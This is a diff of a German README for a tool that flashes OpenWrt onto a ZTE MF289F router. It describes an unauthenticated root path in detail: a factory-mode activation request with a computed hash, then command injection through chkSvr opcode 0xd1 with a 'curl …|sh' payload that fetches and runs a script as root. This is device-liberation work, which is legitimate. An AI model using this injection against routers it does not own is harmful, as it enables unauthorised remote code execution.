@@ -2,22 +2,21 @@
 
 English version & full technical guides: [README.md](README.md)
 
-Praxisgetesteter Software-Umstieg in zwei Stufen von der Vodafone-DE-Originalfirmware "CR_VDFDEMF289FV1.0.0B08" auf Linux 3.14.77 zu dauerhaftem OpenWrt auf dem ZTE MF289F Ver.A(T2), ohne UART-Adapter, ohne Löten und ohne Öffnen des Gehäuses.
+Praxisgetesteter Software-Umstieg in zwei Stufen von der ZTE-Originalfirmware auf Linux 3.14.77 zu dauerhaftem OpenWrt auf dem ZTE MF289F, ohne UART-Adapter, ohne Löten und ohne Öffnen des Gehäuses. Live Ende-zu-Ende getestet auf Vodafone DE "CR_VDFDEMF289FV1.0.0B08" (Ver.A(T2)).
 
-Für eine serielle Wiederherstellung oder andere Länder-Firmwares findest du die klassische 3,3-V-UART-Anleitung im OpenWrt-Wiki: [openwrt.org/toh/zte/mf289f](https://openwrt.org/toh/zte/mf289f).
+Für eine serielle Wiederherstellung oder falls deine Originalfirmware die Factory-API bzw. den Dienst chkSvr nicht bietet, findest du die klassische 3,3-V-UART-Anleitung im OpenWrt-Wiki: [openwrt.org/toh/zte/mf289f](https://openwrt.org/toh/zte/mf289f).
 
 ## Kompatibilität
 
 | Variante / Firmware | Status | Hinweis |
 |---|---|---|
 | Vodafone DE "CR_VDFDEMF289FV1.0.0B08" auf Ver.A(T2) | **Getestet** | Live auf echter Hardware mit OpenWrt 25.12.6 und 24.10.8 durchgeprüft |
-| Vodafone DE "CR_VDFDEMF289FV1.0.0B08" auf Ver.A(T1) | **Ungetestet** | OpenWrt unterstützt T1 und T2 im selben Image und das Backup-Audit erkennt T1, der softwareseitige Umstieg wurde aber noch nicht auf einem T1-Gerät getestet |
-| Andere Vodafone-DE-Versionen wie B05, B07 oder B09 | **Durch Schutzprüfung blockiert** | Das Tool liest zuerst `cr_version` über den nur lesenden chkSvr-Opcode 0xe6 und bricht sicher ab, falls der Wert nicht exakt "CR_VDFDEMF289FV1.0.0B08" ist |
-| Andere Länder-Firmwares wie Vodafone IT, Elisa, Three oder Telekom | **Nicht unterstützt** | Regionale Firmwares weichen ab; nutze dafür die [OpenWrt-Wiki-Anleitung per 3,3-V-UART und TFTP](https://openwrt.org/toh/zte/mf289f) |
+| Vodafone DE "CR_VDFDEMF289FV1.0.0B08" auf Ver.A(T1) | **Ungetestet (erlaubt)** | OpenWrt unterstützt T1 und T2 im selben Image und das Backup-Audit erkennt T1, der softwareseitige Umstieg wurde aber noch nicht auf einem T1-Gerät getestet |
+| Andere MF289F- oder Länder-Firmwares (z. B. andere Vodafone-DE-Builds, Vodafone IT, Elisa, Three, Telekom) | **Ungetestet (Warnung, Weiterfahren möglich)** | Die Offline-Analyse bestätigt, dass dieselbe Factory-Modus-API (`CHANGE_MODE`), `mode_test`/`mode_change` und der Dienst `chkSvr` auch in Vodafone IT B01 vorhanden sind und wahrscheinlich auf vielen weiteren MF289F-Builds existieren. Das Tool warnt statt hart zu blockieren und lässt dich selbst entscheiden, ob du fortfährst; alle MTD-Layout-, UBI-, FIT- und Secure-Boot-Prüfungen bleiben vor jedem Schreibvorgang aktiv |
 
-Die Hardware-Revision steht auf dem Aufkleber an der Unterseite des Routers, und die Firmwareversion lässt sich in der Original-Oberfläche unter http://192.168.0.1 nachsehen. Auch die Verbindungsprüfung in mf289f-flasher liest nur und fährt ausschließlich bei exakt "CR_VDFDEMF289FV1.0.0B08" fort.
+Die Hardware-Revision steht auf dem Aufkleber an der Unterseite des Routers, und die Firmwareversion lässt sich in der Original-Oberfläche unter http://192.168.0.1 nachsehen. Die Verbindungsprüfung in mf289f-flasher liest `cr_version`, warnt bei anderen Builds als Vodafone DE "CR_VDFDEMF289FV1.0.0B08" und lässt dich selbst entscheiden, ob du es versuchst — der CLI-Wizard fragt ausdrücklich nach, und die Web-UI markiert den Build als ungetestet. Falls deine Firmware die Factory-API nicht bietet oder die Hardware-/Secure-Boot-Prüfungen fehlschlagen, nutze die [OpenWrt-Wiki-Anleitung per 3,3-V-UART und TFTP](https://openwrt.org/toh/zte/mf289f).
 
-Wenn du ein Ver.A(T1)-Gerät mit B08 besitzt oder den Flasher unter Windows bzw. macOS nutzt, hilft ein kurzes Feedback mit der Read-only-Prüfausgabe oder dem Ergebnis als [GitHub-Issue](https://github.com/synistr/zte-mf289f-openwrt/issues), die getestete Abdeckung zu erweitern.
+Wenn du ein Ver.A(T1)-Gerät, eine andere Länder- oder Firmware-Version oder den Flasher unter Windows bzw. macOS testest, hilft ein kurzes Feedback mit der Prüf-/Audit-Ausgabe oder dem Ergebnis als [GitHub-Issue](https://github.com/synistr/zte-mf289f-openwrt/issues), die getestete Abdeckung zu erweitern.
 
 ## Vorab lesen
 
@@ -34,9 +33,9 @@ Wichtig für den Ablauf:
 
 ## Schnellstart mit mf289f-flasher
 
-Am einfachsten läuft der gesamte Ablauf über das plattformübergreifende Go-Tool in [flasher/README.md](flasher/README.md). Eine einzige statische Datei bündelt den bestätigten chkSvr-Root-Exploit, Offline-FIT- und SquashFS-Prüfungen, automatisches 20-Partitionen-Vollbackup samt Audit, das eingebettete Skript router_stage1_initramfs.sh, die Stage-2-Installation per SSH und den 4-Kern-Geschwindigkeits-Fix.
+Am einfachsten läuft der gesamte Ablauf über das plattformübergreifende Go-Tool in [flasher/README.md](flasher/README.md). Eine einzige statische Datei bündelt die automatische Factory-Modus-Aktivierung samt chkSvr-Root-Zugriff, Offline-FIT- und SquashFS-Prüfungen, automatisches 20-Partitionen-Vollbackup samt Audit, das eingebettete Skript router_stage1_initramfs.sh, die Stage-2-Installation per SSH und den 4-Kern-Geschwindigkeits-Fix.
 
-Du kannst zwischen der lokalen Browser-Oberfläche und dem geführten Terminal-Wizard wählen, jeweils auf Deutsch und Englisch und mit exakt denselben Go-Sicherheitsprüfungen. Auf Stock Vodafone DE B08 sind weder ein SSH-Server noch eine manuell geöffnete Root-Shell nötig.
+Du kannst zwischen der lokalen Browser-Oberfläche und dem geführten Terminal-Wizard wählen, jeweils auf Deutsch und Englisch und mit exakt denselben Go-Sicherheitsprüfungen. Auf der Originalfirmware sind weder ein Router-Passwort noch ein SSH-Server oder eine manuell geöffnete Root-Shell nötig.
 
 ![mf289f-flasher Web-UI](assets/webui-de.png)
 
@@ -98,14 +97,15 @@ Alle fertigen Befehle für den manuellen Ablauf stehen Schritt für Schritt in [
 
 ## So funktioniert der Root-Zugriff auf der Originalfirmware
 
-Die App braucht kein Router-Passwort und keinen SSH-Server. Sie nutzt denselben bestätigten Weg über den werkseitigen chkSvr-Dienst wie [mf289f_root.py](scripts/mf289f_root.py):
+Dieser zweistufige lokale Root-Weg wurde bei der Firmware-Analyse des originalen ZTE-MF289F-Userlands entdeckt (offline in Vodafone IT B01 analysiert und live auf Vodafone DE B08 bestätigt) und benötigt weder ein Router-Passwort noch einen SSH-Server. Sowohl `mf289f-flasher` als auch das eigenständige Skript [mf289f_root.py](scripts/mf289f_root.py) nutzen ihn:
 
-1. Auf Vodafone DE B08 lauscht chkSvr ohne Authentifizierung auf TCP 3535. Die App fragt zuerst mit dem nur lesenden Opcode 0xe6 die Firmwareversion ab und fährt nur bei exakt "CR_VDFDEMF289FV1.0.0B08" fort.
-2. Der Handler 0xd1 setzt Nutzereingaben ungefiltert in `dd if=/dev/mtd6 of=/var/dump.bin bs=<eingabe> count=1` ein und übergibt die Zeile an eine Shell.
-3. Die App sendet eine kurze Payload wie `x;curl 192.168.0.2:<port>|sh;#`. Das ungültige `bs=x` lässt dd abbrechen, bevor Flash oder eine Dump-Datei geöffnet wird. Das Semikolon startet danach curl, und `#` kommentiert den angehängten Rest aus.
-4. Über curl wird ein temporäres Skript vom PC geladen und im chkSvr-Kontext als Root mit uid 0 ausgeführt. Das Skript überträgt Ausgabe und Exit-Code binärsicher zurück an einen temporären HTTP-Listener auf dem PC, geschützt durch ein zufälliges Token sowie MD5- und SHA-256-Prüfungen. Danach wird der Listener geschlossen, und auf dem Router wird kein dauerhafter Dienst installiert.
+1. **Factory-Modus aktivieren (`CHANGE_MODE`):** Der Factory-Dienst chkSvr lauscht auf TCP 3535 nur, wenn der Factory-Modus (`fac_mode=1`) aktiv ist. Ist TCP 3535 geschlossen, weil der Router im Normalmodus (`fac_mode=0`) läuft, aktiviert das Tool den Factory-Modus automatisch über die Stock-Web-API auf Port 80: Es liest die öffentlich abfragbaren Felder `wa_inner_version`, `cr_version` und `RD` über `/goform/goform_get_cmd_process`, berechnet `AD = md5(md5(wa_inner_version + cr_version) + RD)` und sendet `goformId=CHANGE_MODE&change_mode=1&AD=<AD>` per POST an `/goform/goform_set_cmd_process`. Anders als beim MF286D führt das auf dem MF289F `mode_change 1` aus und startet chkSvr im laufenden Originalsystem ohne Neustart; danach wartet das Tool kurz, bis TCP 3535 offen ist.
+2. **Versionsabfrage (`0xe6`):** Sobald chkSvr ohne Authentifizierung auf TCP 3535 erreichbar ist, liest das Tool mit dem nur lesenden Opcode 0xe6 `cr_version` aus. Vodafone DE "CR_VDFDEMF289FV1.0.0B08" ist live geprüft; bei jedem anderen Firmware-String gibt das Tool eine Warnung aus statt zu blockieren und lässt dich entscheiden, ob du fortfährst (der CLI-Wizard fragt ausdrücklich nach, und die Web-UI markiert den Build als ungetestet, während alle MTD-, UBI-, FIT- und Secure-Boot-Prüfungen aktiv bleiben).
+3. **Befehlsinjektion (`0xd1`):** Der Handler 0xd1 setzt Nutzereingaben ungefiltert in `dd if=/dev/mtd6 of=/var/dump.bin bs=<eingabe> count=1` ein und übergibt die Zeile an eine Shell.
+4. **Kurze Payload:** Das Tool sendet eine kurze Payload wie `x;curl 192.168.0.2:<port>|sh;#`. Das ungültige `bs=x` lässt dd abbrechen, bevor Flash oder eine Dump-Datei geöffnet wird. Das Semikolon startet danach curl, und `#` kommentiert den angehängten Rest aus.
+5. **Temporärer Root-Zugriff:** Über curl wird ein temporäres Skript vom PC geladen und im chkSvr-Kontext als Root mit uid 0 ausgeführt. Das Skript überträgt Ausgabe und Exit-Code binärsicher zurück an einen temporären HTTP-Listener auf dem PC, geschützt durch ein zufälliges Token sowie MD5- und SHA-256-Prüfungen. Danach wird der Listener geschlossen, und auf dem Router wird kein dauerhafter Dienst installiert.
 
-Die technische Herleitung mit Request- und Response-Größen, dem 80-Byte-Limit und dem SIGPIPE-sicheren Stage-1-Ablauf steht in [02-openwrt-installation.md](guides/02-openwrt-installation.md). Die vollständige Implementierung liegt in [stockroot.go](flasher/internal/stockroot/stockroot.go).
+Da `CHANGE_MODE`, `mode_test`/`mode_change` und `chkSvr` zum gemeinsamen ZTE-Userland gehören (bestätigt in Vodafone IT B01 ebenso wie in Vodafone DE B08), funktioniert derselbe Weg wahrscheinlich auch auf anderen MF289F-Firmware-Varianten und möglicherweise verwandten ZTE-Geräten. Die technische Herleitung mit Request- und Response-Größen, dem 80-Byte-Limit und dem SIGPIPE-sicheren Stage-1-Ablauf steht in [02-openwrt-installation.md](guides/02-openwrt-installation.md). Die vollständige Implementierung liegt in [stockroot.go](flasher/internal/stockroot/stockroot.go).
 
 ## Geprüfte Hardware und Ergebnis
 
@@ -129,7 +129,8 @@ Alle Angaben wurden auf einem realen Ver.A(T2)-Gerät geprüft.
    Eigenes squashfs-sysupgrade.bin erstellen und prüfen
 
 2. Automatischer Root-Zugriff und Vollbackup
-   CR_VDFDEMF289FV1.0.0B08 per chkSvr 0xe6 prüfen, dann bestätigte 0xd1-Injection nutzen
+   Factory-Modus per CHANGE_MODE aktivieren, falls TCP 3535 geschlossen ist
+   cr_version per chkSvr 0xe6 lesen (warnt bei ungetesteten Builds), dann temporären Root über 0xd1 öffnen
    /proc/mtd prüfen: mtd9 = 0:ART, mtd17 = rootfs
    mtd0..mtd7 per mtdblock und mtd8..mtd19 per nanddump --bb=padbad sichern
    Rohes FIT-Magic 0xd00dfeed im Stock-Kernel prüfen (Secure Boot AUS)
@@ -154,13 +155,13 @@ Nach dem Flash leuchten **Power** und **Network** dauerhaft, während die **WLAN
 
 - **Prüfung oder Backup hängt oder läuft in einen Timeout:** Meist blockiert eine lokale Firewall, ein VPN oder ein zweiter Netzwerkadapter den temporären HTTP-Callback vom Router zum PC. VPN vorübergehend trennen, den Callback in der Firewall zulassen — unter Windows im **Privaten Netzwerk**, unter Linux etwa mit `sudo ufw allow from 192.168.0.1` — oder die eigene 192.168.0.x-Adresse explizit mit `--local-ip` übergeben.
 - **192.168.1.1 nach dem Stage-1-Neustart nicht erreichbar:** 60 bis 90 Sekunden abwarten und sicherstellen, dass das Ethernet-Kabel im **LAN**-Port statt im **WAN**-Port steckt. Im Zweifel einfach die andere Buchse auf der Rückseite testen.
-- **Meldung "Nicht unterstützte Firmware":** Wenn die nur lesende `cr_version`-Prüfung deinen Router ablehnt, umgeh sie nicht. Dieser Weg ist ausschließlich für Vodafone DE "CR_VDFDEMF289FV1.0.0B08" bestätigt.
+- **Warnung wegen ungetesteter Firmware oder Factory-Modus / chkSvr nicht erreichbar:** Live Ende-zu-Ende geprüft wurde bisher nur Vodafone DE "CR_VDFDEMF289FV1.0.0B08", daher zeigen andere Builds eine Warnung statt hart zu blockieren. Wenn du trotzdem fortfährst, erstelle zuerst das reine Lese-Backup aller 20 Partitionen samt Offline-Audit — die Prüfungen auf MTD-Layout (`mtd9=0:ART`, `mtd17=rootfs`), UBI, FIT und Secure Boot schützen dich weiterhin vor jedem Schreibvorgang. Schlägt `CHANGE_MODE` fehl oder öffnet sich TCP 3535 auf deiner Firmware nicht, nutze die [OpenWrt-Wiki-Anleitung per 3,3-V-UART und TFTP](https://openwrt.org/toh/zte/mf289f).
 - **Stage 1 sicher zurückgesetzt mit Exit-Code 31:** Der Original-Kernel wurde Byte-für-Byte aus dem RAM wiederhergestellt und geprüft, dein Router ist also sicher zurück auf Stock-Firmware. Prüfe zuerst Router-Ausgabe und Speicherstatus per `./mf289f-flasher root 'ubinfo -a; dmesg | tail -n 40'`, bevor du normal auf Stock bleibst, neu startest oder erneut testest.
 - **Stage-1-Rollback fehlgeschlagen mit Exit-Code 32:** **Den Router nicht neu starten und nicht vom Strom trennen.**
   - Folge dem Hinweisbanner bzw. der CLI-Ausgabe, um `/tmp/stock_kernel_backup.bin` per `./mf289f-flasher root` manuell wiederherzustellen, solange das System noch läuft.
   - Für die Live-Auswertung sammle die komplette Ausgabe von `ubinfo -a`, `dmesg` und `/proc/mtd` zusammen mit der Partitionstabelle aus [01-hardware-mtd-and-backup.md](guides/01-hardware-mtd-and-backup.md) und geh sie mit einem starken Coding-/Reasoning-Modell durch, oder frag per [GitHub-Issue](https://github.com/synistr/zte-mf289f-openwrt/issues), im [OpenWrt-Forum](https://forum.openwrt.org/) oder im [OpenWrt-Live-Chat über Matrix und IRC](https://openwrt.org/contact) nach.
   - Prüfe jeden Schreibbefehl selbst, damit mtd9 "0:ART" und mtd17 "rootfs" bleibt.
-- **Zurück zur Originalfirmware:** Einen automatisierten Rückweg auf Stock-Firmware gibt es nicht, weil chkSvr nur auf der Vodafone-Originalfirmware existiert und unter OpenWrt fehlt. Da OpenWrt Bootloader, Kalibrierung, MAC, Konfiguration und Stock-Web-UI unberührt lässt, liefert dein 20-Partitionen-Vollbackup alle Dateien für eine manuelle Wiederherstellung.
+- **Zurück zur Originalfirmware:** Einen automatisierten Rückweg auf Stock-Firmware gibt es nicht, weil chkSvr nur auf der ZTE-Originalfirmware existiert und unter OpenWrt fehlt. Da OpenWrt Bootloader, Kalibrierung, MAC, Konfiguration und Stock-Web-UI unberührt lässt, liefert dein 20-Partitionen-Vollbackup alle Dateien für eine manuelle Wiederherstellung.
 - **Wiederherstellung bei Brick:** Startet der Router nach einem fehlgeschlagenen Flash nicht mehr, ist ein 3,3-V-UART-Adapter nach der [OpenWrt-Wiki-Anleitung](https://openwrt.org/toh/zte/mf289f) nötig, wobei das direkte Flashen von OpenWrt meist einfacher ist als der Rückweg auf Stock.
 - **Sonderfälle und Hilfe:** Öffne ein [GitHub-Issue](https://github.com/synistr/zte-mf289f-openwrt/issues) mit dem passenden Log-Auszug, oder frag im [OpenWrt-Forum](https://forum.openwrt.org/) bzw. im [OpenWrt-Live-Chat über Matrix und IRC](https://openwrt.org/contact) nach. Lade niemals mtd09.bin, mtd10.bin oder mtd12.bin hoch, da sie gerätespezifische Kennungen und Zugangsdaten enthalten.
 
